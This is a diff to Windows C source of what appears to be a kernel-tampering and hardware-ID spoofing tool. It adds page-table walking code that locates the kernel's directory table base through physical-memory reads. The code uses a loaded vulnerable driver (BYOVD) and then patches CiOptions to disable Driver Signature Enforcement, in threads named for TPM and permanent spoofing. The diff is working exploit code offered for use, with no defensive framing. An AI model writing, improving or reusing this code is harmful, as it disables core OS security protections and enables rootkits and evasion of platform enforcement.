@@ -1458,9 +1458,35 @@ static BOOL PhysWrite(ULONG_PTR pa, PVOID buf, ULONG sz)
 
 static ULONG_PTR g_DTB = 0;
 
+/* Quick V2P that takes an explicit DTB (doesn't use g_DTB) */
+static ULONG_PTR V2P_WithDTB(ULONG_PTR dtb, ULONG_PTR va)
+{
+    ULONG_PTR e;
+    if (!PhysRead(dtb+((va>>39)&0x1FF)*8, &e, 8)||!(e&1)) return 0;
+    ULONG_PTR pdpt = e & 0x000FFFFFFFFFF000ULL;
+    if (!PhysRead(pdpt+((va>>30)&0x1FF)*8, &e, 8)||!(e&1)) return 0;
+    if (e&0x80) return (e&0x000FFFFFC0000000ULL)+(va&0x3FFFFFFF);
+    ULONG_PTR pd = e & 0x000FFFFFFFFFF000ULL;
+    if (!PhysRead(pd+((va>>21)&0x1FF)*8, &e, 8)||!(e&1)) return 0;
+    if (e&0x80) return (e&0x000FFFFFFFE00000ULL)+(va&0x1FFFFF);
+    ULONG_PTR pt = e & 0x000FFFFFFFFFF000ULL;
+    if (!PhysRead(pt+((va>>12)&0x1FF)*8, &e, 8)||!(e&1)) return 0;
+    return (e&0x000FFFFFFFFFF000ULL)+(va&0xFFF);
+}
+
 static BOOL ValidateDTB(ULONG_PTR candidate)
 {
     if (!candidate || (candidate & 0xFFF)) return FALSE;
+    /* If we know ntoskrnl VA, use it as the definitive test */
+    if (g_NtBase) {
+        ULONG_PTR pa = V2P_WithDTB(candidate, g_NtBase);
+        if (!pa) return FALSE;
+        /* Verify: read MZ header from the physical address */
+        USHORT mz = 0;
+        if (!PhysRead(pa, &mz, 2) || mz != 0x5A4D) return FALSE;
+        return TRUE;
+    }
+    /* Fallback: structural check if ntoskrnl VA not yet known */
     UCHAR pml4[0x1000];
     if (!PhysRead(candidate, pml4, 0x1000)) return FALSE;
     int kernelEntries = 0;
@@ -1470,9 +1496,7 @@ static BOOL ValidateDTB(ULONG_PTR candidate)
         if (e & 1) kernelEntries++;
         if ((e & 0x000FFFFFFFFFF000ULL) == candidate && (e & 1)) selfRef = TRUE;
     }
-    /* Real kernel PML4 has many present entries (20+); KPTI user shadow has very few */
-    if (selfRef && kernelEntries >= 10) return TRUE;
-    return FALSE;
+    return (selfRef && kernelEntries >= 20);
 }
 
 static ULONG_PTR FindDTB(void)
@@ -2258,13 +2282,12 @@ static DWORD ThreadBootDriverInstallInner(void)
     LogOk(L"BYOVD loaded");
 
     /* Phase 2: DTB */
-    LogInfo(L"Finding DTB...");
+    FindModuleBases();
+    if (!g_NtBase) { LogFail(L"ntoskrnl not found"); UnloadVulnDriver(); goto cleanup_files; }
+    LogInfo(L"Finding DTB (NtBase=%llX)...", (ULONG64)g_NtBase);
     g_DTB = FindDTB();
     if (!g_DTB) { LogFail(L"DTB not found"); UnloadVulnDriver(); goto cleanup_files; }
     LogOk(L"DTB found");
-
-    FindModuleBases();
-    if (!g_NtBase) { LogFail(L"ntoskrnl not found"); UnloadVulnDriver(); goto cleanup_files; }
 
     /* Phase 3: DSE */
     LogInfo(L"DSE bypass...");
@@ -2418,11 +2441,11 @@ static DWORD WINAPI ThreadTpmSpoof(LPVOID lpParam)
                 }
             }
             if (memOk) {
-                    LogInfo(L"[6/6] Finding DTB...");
+                    FindModuleBases();
+                    LogInfo(L"[6/6] Finding DTB (NtBase=%llX)...", (ULONG64)g_NtBase);
                     g_DTB = FindDTB();
                     if (g_DTB) {
                         LogInfo(L"[6/6] DTB=%llX, patching DSE...", g_DTB);
-                        FindModuleBases();
                         if (g_NtBase && FindCiOptions() && PatchDSE()) {
                             LogOk(L"DSE disabled");
                             WCHAR sysDir[MAX_PATH]; GetSystemDirectoryW(sysDir, MAX_PATH);
@@ -2539,10 +2562,11 @@ static DWORD WINAPI ThreadPermanentSpoof(LPVOID lpParam)
                 }
             }
             if (memOk2) {
+                    FindModuleBases();
+                    LogInfo(L"[3/9] Finding DTB (NtBase=%llX)...", (ULONG64)g_NtBase);
                     g_DTB = FindDTB();
                     if (g_DTB) {
                         LogInfo(L"[3/9] DTB=%llX, patching DSE...", g_DTB);
-                        FindModuleBases();
                         if (g_NtBase && FindCiOptions() && PatchDSE()) {
                             LogOk(L"DSE disabled");
                             WCHAR sysDir[MAX_PATH]; GetSystemDirectoryW(sysDir, MAX_PATH);
